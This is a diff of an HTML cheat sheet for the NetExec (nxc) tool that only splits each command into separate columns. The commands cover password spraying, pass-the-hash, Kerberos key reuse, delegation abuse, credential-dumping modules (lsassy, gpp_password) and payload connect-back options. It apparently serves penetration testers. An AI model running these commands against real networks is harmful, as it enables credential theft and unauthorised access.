-  <tr><td class="label">nxc smb targets.txt -u user -p pass --jitter 3</td><td class="desc">Random delay between requests (fixed seconds)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt -u user -p pass --jitter 2-5</td><td class="desc">Random delay between requests (range)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt -u user -p pass --verbose</td><td class="desc">Verbose output</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt -u user -p pass --debug</td><td class="desc">Debug mode output</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt -u user -p pass --log output.log</td><td class="desc">Save output to log file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt -u user -p pass --no-progress</td><td class="desc">Disable progress bar (useful when logging)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt -u user -p pass -6</td><td class="desc">Force IPv6</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt -u user -p pass --dns-server 8.8.8.8</td><td class="desc">Custom DNS server</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt -u user -p pass --dns-tcp --dns-timeout 3</td><td class="desc">DNS over TCP with timeout</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u user -p pass -t 256</td><td class="desc">Set number of threads (default: 256)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u user -p pass --timeout 10</td><td class="desc">Connection timeout per thread (seconds)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u user -p pass --jitter 3</td><td class="desc">Random delay between requests (fixed seconds)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u user -p pass --jitter 2-5</td><td class="desc">Random delay between requests (range)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u user -p pass --verbose</td><td class="desc">Verbose output</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u user -p pass --debug</td><td class="desc">Debug mode output</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u user -p pass --log output.log</td><td class="desc">Save output to log file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u user -p pass --no-progress</td><td class="desc">Disable progress bar (useful when logging)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u user -p pass -6</td><td class="desc">Force IPv6</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u user -p pass --dns-server 8.8.8.8</td><td class="desc">Custom DNS server</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u user -p pass --dns-tcp --dns-timeout 3</td><td class="desc">DNS over TCP with timeout</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>Auth Flags (Universal)</h2>
 <table>
-  <tr><td class="label">nxc &lt;proto&gt; target -u user -p 'Pass'</td><td class="desc">Cleartext password (wrap special chars in quotes)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc &lt;proto&gt; target -u user -H NTHASH</td><td class="desc">Pass-the-Hash</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc &lt;proto&gt; target -u user -p 'Pass' -k</td><td class="desc">Kerberos auth with password</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc &lt;proto&gt; target -u user --use-kcache -k</td><td class="desc">Kerberos using existing ccache (KRB5CCNAME)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc &lt;proto&gt; target -u user --aesKey AESKEY -k</td><td class="desc">Kerberos with AES key</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc &lt;proto&gt; target -u user -p 'Pass' -k --kdcHost dc01</td><td class="desc">Kerberos with explicit KDC hostname</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc &lt;proto&gt; target -u user -p 'Pass' -d DOMAIN</td><td class="desc">Specify domain</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc &lt;proto&gt; target -u user -p 'Pass' --local-auth</td><td class="desc">Local authentication</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc &lt;proto&gt; target -u user -p 'Pass' --delegate admin@domain</td><td class="desc">S4U delegation — act as specified user</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc &lt;proto&gt; target -id 1</td><td class="desc">Use credential ID from nxc database</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc &lt;proto&gt; target --pfx-cert cert.pfx --pfx-pass 'pass'</td><td class="desc">Certificate (PFX) auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc &lt;proto&gt; target --pem-cert cert.pem --pem-key key.pem</td><td class="desc">Certificate (PEM) auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc &lt;proto&gt; target</td><td class="cmd">-u user -p 'Pass'</td><td class="desc">Cleartext password (wrap special chars in quotes)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc &lt;proto&gt; target</td><td class="cmd">-u user -H NTHASH</td><td class="desc">Pass-the-Hash</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc &lt;proto&gt; target</td><td class="cmd">-u user -p 'Pass' -k</td><td class="desc">Kerberos auth with password</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc &lt;proto&gt; target</td><td class="cmd">-u user --use-kcache -k</td><td class="desc">Kerberos using existing ccache (KRB5CCNAME)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc &lt;proto&gt; target</td><td class="cmd">-u user --aesKey AESKEY -k</td><td class="desc">Kerberos with AES key</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc &lt;proto&gt; target</td><td class="cmd">-u user -p 'Pass' -k --kdcHost dc01</td><td class="desc">Kerberos with explicit KDC hostname</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc &lt;proto&gt; target</td><td class="cmd">-u user -p 'Pass' -d DOMAIN</td><td class="desc">Specify domain</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc &lt;proto&gt; target</td><td class="cmd">-u user -p 'Pass' --local-auth</td><td class="desc">Local authentication</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc &lt;proto&gt; target</td><td class="cmd">-u user -p 'Pass' --delegate admin@domain</td><td class="desc">S4U delegation — act as specified user</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc &lt;proto&gt; target</td><td class="cmd">-id 1</td><td class="desc">Use credential ID from nxc database</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc &lt;proto&gt; target</td><td class="cmd">--pfx-cert cert.pfx --pfx-pass 'pass'</td><td class="desc">Certificate (PFX) auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc &lt;proto&gt; target</td><td class="cmd">--pem-cert cert.pem --pem-key key.pem</td><td class="desc">Certificate (PEM) auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>Spray &amp; Bruteforce Flags</h2>
 <table>
-  <tr><td class="label">nxc smb targets.txt -u users.txt -p 'Pass' --continue-on-success</td><td class="desc">Don't stop after first valid hit — spray all targets</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt -u users.txt -p passwords.txt --no-bruteforce</td><td class="desc">Pair u:p 1:1 — no cross-product bruteforce</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt -u users.txt -p 'Pass' --gfail-limit 10</td><td class="desc">Stop after 10 global failures</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt -u users.txt -p 'Pass' --ufail-limit 3</td><td class="desc">Stop per-user after 3 failures</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt -u users.txt -p 'Pass' --fail-limit 5</td><td class="desc">Stop per-host after 5 failures</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt -u users.txt -p 'Pass' --ignore-pw-decoding</td><td class="desc">Ignore password decoding errors</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u users.txt -p 'Pass' --continue-on-success</td><td class="desc">Don't stop after first valid hit — spray all targets</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u users.txt -p passwords.txt --no-bruteforce</td><td class="desc">Pair u:p 1:1 — no cross-product bruteforce</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u users.txt -p 'Pass' --gfail-limit 10</td><td class="desc">Stop after 10 global failures</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u users.txt -p 'Pass' --ufail-limit 3</td><td class="desc">Stop per-user after 3 failures</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u users.txt -p 'Pass' --fail-limit 5</td><td class="desc">Stop per-host after 5 failures</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd">-u users.txt -p 'Pass' --ignore-pw-decoding</td><td class="desc">Ignore password decoding errors</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>Server / Payload Options</h2>
 <table>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --server https</td><td class="desc">Use HTTPS for payload server (default)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --server http</td><td class="desc">Use HTTP for payload server</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --server-host 0.0.0.0 --server-port 8000</td><td class="desc">Bind payload server to custom host/port</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --connectback-host 10.10.10.99</td><td class="desc">Override callback IP (useful behind NAT)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --server https</td><td class="desc">Use HTTPS for payload server (default)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --server http</td><td class="desc">Use HTTP for payload server</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --server-host 0.0.0.0 --server-port 8000</td><td class="desc">Bind payload server to custom host/port</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --connectback-host 10.10.10.99</td><td class="desc">Override callback IP (useful behind NAT)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>Module Usage</h2>
 <table>
-  <tr><td class="label">nxc smb -L</td><td class="desc">List all available SMB modules</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ldap -L</td><td class="desc">List all available LDAP modules</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc mssql -L</td><td class="desc">List all available MSSQL modules</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb -M lsassy --options</td><td class="desc">Show options for a specific module</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M lsassy -M gpp_password</td><td class="desc">Run multiple modules simultaneously</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M spider_plus -o DOWNLOAD_FLAG=True OUTPUT_FOLDER=/tmp/output</td><td class="desc">Module options with -o KEY=value</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb -L</td><td class="cmd"></td><td class="desc">List all available SMB modules</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ldap -L</td><td class="cmd"></td><td class="desc">List all available LDAP modules</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc mssql -L</td><td class="cmd"></td><td class="desc">List all available MSSQL modules</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb -M lsassy</td><td class="cmd">--options</td><td class="desc">Show options for a specific module</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M lsassy -M gpp_password</td><td class="desc">Run multiple modules simultaneously</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M spider_plus -o DOWNLOAD_FLAG=True OUTPUT_FOLDER=/tmp/output</td><td class="desc">Module options with -o KEY=value</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>Target Formats</h2>
 <table>
-  <tr><td class="label">nxc smb 192.168.1.10</td><td class="desc">Single host</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.0/24</td><td class="desc">CIDR range</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.1-100</td><td class="desc">IP range</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt</td><td class="desc">File with targets (one per line)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb dc01.domain.local</td><td class="desc">Hostname</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd"></td><td class="desc">Single host</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.0/24</td><td class="cmd"></td><td class="desc">CIDR range</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.1-100</td><td class="cmd"></td><td class="desc">IP range</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb targets.txt</td><td class="cmd"></td><td class="desc">File with targets (one per line)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb dc01.domain.local</td><td class="cmd"></td><td class="desc">Hostname</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>nxc Database (nxcdb)</h2>
 <table>
-  <tr><td class="label">nxcdb</td><td class="desc">Enter interactive database console</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --generate-hosts-file hosts.txt</td><td class="desc">Generate /etc/hosts-style file from scan results</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --generate-krb5-file krb5.conf</td><td class="desc">Generate krb5.conf from scan results</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxcdb</td><td class="cmd"></td><td class="desc">Enter interactive database console</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --generate-hosts-file hosts.txt</td><td class="desc">Generate /etc/hosts-style file from scan results</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --generate-krb5-file krb5.conf</td><td class="desc">Generate krb5.conf from scan results</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 </div><!-- /general -->
